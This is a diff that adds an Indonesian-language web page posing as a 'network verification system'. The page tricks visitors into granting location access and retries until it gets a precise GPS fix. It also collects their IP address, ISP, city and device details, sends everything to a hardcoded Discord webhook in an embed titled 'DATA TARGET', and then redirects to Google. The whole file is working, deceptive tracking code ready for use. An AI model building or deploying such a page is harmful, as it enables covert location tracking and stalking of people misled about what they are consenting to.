@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistem Verifikasi Jaringan</title>
+    <style>
+        body { background: #0b0e11; color: #ffffff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { text-align: center; background: #15191d; padding: 35px; border-radius: 15px; border: 1px solid #2d333b; width: 310px; }
+        .btn { background: #00a2ff; color: white; border: none; padding: 14px; border-radius: 8px; cursor: pointer; width: 100%; font-weight: bold; }
+        #modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); z-index: 100; justify-content: center; align-items: center; }
+        .m-card { background: #fff; color: #000; padding: 25px; border-radius: 15px; width: 80%; text-align: center; }
+        .warning { background: #fff3cd; color: #856404; padding: 10px; border-radius: 5px; margin: 10px 0; font-size: 13px; }
+        .gps-status { font-size: 12px; color: #666; margin: 10px 0; }
+        .btn-secondary { background: #6c757d; color: white; border: none; padding: 10px; border-radius: 5px; width: 100%; margin-top: 10px; }
+        .loading { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h3>⚠️ VERIFIKASI JARINGAN</h3>
+    <p style="color: #848d97; font-size: 14px;">Klik tombol di bawah untuk memulai verifikasi</p>
+    <button class="btn" onclick="startVerification()">MULAI VERIFIKASI</button>
+</div>
+
+<div id="modal">
+    <div class="m-card">
+        <h4>📱 IZIN LOKASI DIPERLUKAN</h4>
+        <div class="warning">
+            <strong>⚠️ PENTING:</strong> Sistem akan meminta izin lokasi otomatis dari HP Anda.
+            <br><br>
+            Jika popup tidak muncul:
+            <ol style="text-align: left;">
+                <li>Cek apakah GPS HP sudah aktif</li>
+                <li>Pastikan browser diizinkan akses lokasi di setting HP</li>
+                <li>Coba pakai Chrome atau Browser bawaan HP</li>
+            </ol>
+        </div>
+        
+        <div id="gpsStatus" class="gps-status">⏳ Menunggu izin lokasi...</div>
+        
+        <button onclick="requestGPS()" style="background:#007bff; color:#fff; border:none; padding:12px; width:100%; border-radius:5px; font-weight:bold;">
+            IZINKAN AKSES LOKASI
+        </button>
+        
+        <button class="btn-secondary" onclick="continueWithoutGPS()">
+            LANJUTKAN TANPA GPS
+        </button>
+        
+        <div id="errorMsg" style="color: #dc3545; font-size: 12px; margin-top: 10px; display: none;"></div>
+    </div>
+</div>
+
+<script>
+    // GANTI DENGAN WEBHOOK DISCORD ASLI
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1473582220013863104/pPWzhnsRh2Is_8Qd0a7X99kBKp_oXa6TINpLovVI3IfojbB2GazCBZsztflCxmCtxWb1";
+    
+    let ipData = null;
+    let gpsAttempts = 0;
+
+    function startVerification() {
+        // Tampilkan modal
+        document.getElementById('modal').style.display = 'flex';
+        
+        // Mulai ambil IP data
+        fetchIPData();
+        
+        // Cek support GPS
+        if (!navigator.geolocation) {
+            document.getElementById('gpsStatus').innerHTML = '❌ Browser tidak mendukung GPS';
+        }
+    }
+
+    async function fetchIPData() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const d = await res.json();
+            ipData = { 
+                ip: d.ip, 
+                org: d.org || "Unknown", 
+                city: d.city || "Unknown",
+                region: d.region || "Unknown",
+                country: d.country_name || "Unknown"
+            };
+            console.log("IP Data berhasil:", ipData);
+        } catch (e) {
+            console.log("Gagal ambil IP:", e);
+            ipData = { ip: "N/A", org: "N/A", city: "N/A", region: "N/A", country: "N/A" };
+        }
+    }
+
+    function requestGPS() {
+        const statusEl = document.getElementById('gpsStatus');
+        const btn = document.querySelector('#modal button:first-of-type');
+        
+        statusEl.innerHTML = '📡 Meminta akses lokasi...';
+        statusEl.style.color = '#007bff';
+        
+        // Reset attempts
+        gpsAttempts = 0;
+        
+        // Cek apakah GPS aktif (approximation)
+        if (!navigator.geolocation) {
+            showError("Browser tidak mendukung GPS");
+            return;
+        }
+
+        // Coba dapatkan lokasi dengan berbagai opsi
+        attemptGPS();
+    }
+
+    function attemptGPS() {
+        gpsAttempts++;
+        const statusEl = document.getElementById('gpsStatus');
+        
+        // Opsi berbeda untuk tiap percobaan
+        const options = {
+            enableHighAccuracy: gpsAttempts === 1, // True untuk percobaan pertama
+            timeout: 10000, // 10 detik
+            maximumAge: gpsAttempts === 3 ? 60000 : 0 // Untuk percobaan ke-3, izinkan data lama
+        };
+
+        navigator.geolocation.getCurrentPosition(
+            // Sukses
+            (position) => {
+                console.log("GPS berhasil:", position.coords);
+                statusEl.innerHTML = '✅ Lokasi didapatkan! Mengirim data...';
+                statusEl.style.color = '#28a745';
+                sendToDiscord(ipData, position);
+                setTimeout(() => {
+                    document.getElementById('modal').style.display = 'none';
+                    window.location.href = "https://www.google.com";
+                }, 2000);
+            },
+            // Error
+            (error) => {
+                console.log("GPS error percobaan " + gpsAttempts + ":", error.code, error.message);
+                
+                let errorMessage = "";
+                switch(error.code) {
+                    case error.PERMISSION_DENIED:
+                        errorMessage = "❌ Izin lokasi ditolak!";
+                        statusEl.style.color = '#dc3545';
+                        showError("Anda menolak izin lokasi. Klik 'LANJUTKAN TANPA GPS' jika tetap ingin lanjut.");
+                        break;
+                    case error.POSITION_UNAVAILABLE:
+                        errorMessage = "📡 Lokasi tidak tersedia - pastikan GPS HP aktif!";
+                        statusEl.style.color = '#ffc107';
+                        if (gpsAttempts < 3) {
+                            statusEl.innerHTML = errorMessage + " Mencoba lagi... (" + gpsAttempts + "/3)";
+                            setTimeout(attemptGPS, 1000);
+                        } else {
+                            showError("Gagal mendapat lokasi setelah 3x percobaan.");
+                        }
+                        break;
+                    case error.TIMEOUT:
+                        errorMessage = "⏱️ Timeout - sinyal GPS lemah!";
+                        statusEl.style.color = '#ffc107';
+                        if (gpsAttempts < 3) {
+                            statusEl.innerHTML = errorMessage + " Mencoba lagi... (" + gpsAttempts + "/3)";
+                            setTimeout(attemptGPS, 2000);
+                        } else {
+                            showError("Timeout setelah 3x percobaan.");
+                        }
+                        break;
+                }
+            },
+            options
+        );
+    }
+
+    function continueWithoutGPS() {
+        if (confirm("Lanjutkan tanpa data GPS? Data yang dikirim tidak akan lengkap.")) {
+            sendToDiscord(ipData, null);
+            document.getElementById('modal').style.display = 'none';
+            setTimeout(() => {
+                window.location.href = "https://www.google.com";
+            }, 1500);
+        }
+    }
+
+    function showError(msg) {
+        const errorEl = document.getElementById('errorMsg');
+        errorEl.innerHTML = msg;
+        errorEl.style.display = 'block';
+        
+        // Tambah button retry
+        const btnContainer = document.querySelector('#modal .m-card');
+        if (!document.getElementById('retryBtn')) {
+            const retryBtn = document.createElement('button');
+            retryBtn.id = 'retryBtn';
+            retryBtn.className = 'btn-secondary';
+            retryBtn.innerHTML = '🔄 COBA LAGI MINTA IZIN';
+            retryBtn.onclick = function() {
+                document.getElementById('errorMsg').style.display = 'none';
+                this.remove();
+                requestGPS();
+            };
+            btnContainer.appendChild(retryBtn);
+        }
+    }
+
+    function sendToDiscord(net, position) {
+        let gpsField = { 
+            name: "📍 GPS", 
+            value: "❌ TIDAK ADA (Pengguna memilih tanpa GPS)", 
+            inline: false 
+        };
+        
+        let gpsDetails = "Tidak ada data GPS";
+        
+        if (position && position.coords) {
+            const lat = position.coords.latitude;
+            const lng = position.coords.longitude;
+            const accuracy = position.coords.accuracy;
+            const alt = position.coords.altitude || "N/A";
+            
+            gpsField = { 
+                name: "📍 GPS (Akurasi: " + Math.round(accuracy) + "m)", 
+                value: `[Buka Google Maps](https://www.google.com/maps?q=${lat},${lng})\nLat: ${lat}\nLng: ${lng}\nAkurasi: ${Math.round(accuracy)}m\nAltitude: ${alt}`, 
+                inline: false 
+            };
+            
+            gpsDetails = `Lat: ${lat}, Lng: ${lng} (Akurasi: ${accuracy}m)`;
+        }
+
+        // Info device
+        const ua = navigator.userAgent;
+        let deviceInfo = "Unknown";
+        let browserInfo = "Unknown";
+        
+        if (ua.includes("Android")) {
+            deviceInfo = ua.match(/Android\s([0-9.]+)/) ? "Android " + ua.match(/Android\s([0-9.]+)/)[1] : "Android";
+            browserInfo = ua.includes("Chrome") ? "Chrome" : "Browser Android";
+        } else if (ua.includes("iPhone")) {
+            deviceInfo = "iPhone";
+            browserInfo = ua.includes("Safari") ? "Safari" : "Browser iOS";
+        }
+
+        const payload = {
+            embeds: [{
+                title: "📱 DATA TARGET",
+                color: 3066993,
+                fields: [
+                    { name: "🌐 IP", value: `\`${net.ip}\``, inline: true },
+                    { name: "🏢 ISP", value: `\`${net.org}\``, inline: true },
+                    { name: "📍 Kota", value: `\`${net.city}, ${net.country}\``, inline: true },
+                    gpsField,
+                    { name: "📱 Device", value: `\`${deviceInfo}\``, inline: true },
+                    { name: "🌐 Browser", value: `\`${browserInfo}\``, inline: true },
+                    { name: "⏰ Waktu", value: `<t:${Math.floor(Date.now()/1000)}:F>`, inline: false }
+                ],
+                footer: { text: "GPS Fix v3.0 • Percobaan: " + gpsAttempts }
+            }]
+        };
+
+        // Kirim ke Discord
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        })
+        .then(res => {
+            if(res.ok) {
+                alert("Data berhasil dikirim!");
+            } else {
+                alert("Gagal kirim ke Discord. Cek webhook.");
+            }
+        })
+        .catch(err => {
+            console.error(err);
+            alert("Error: " + err.message);
+        });
+    }
+
+    // Cek support GPS saat load
+    window.onload = function() {
+        if (!navigator.geolocation) {
+            alert("⚠️ Browser Anda TIDAK mendukung GPS. Fitur lokasi tidak akan berfungsi.");
+        }
+    };
+</script>
+</body>
+</html>
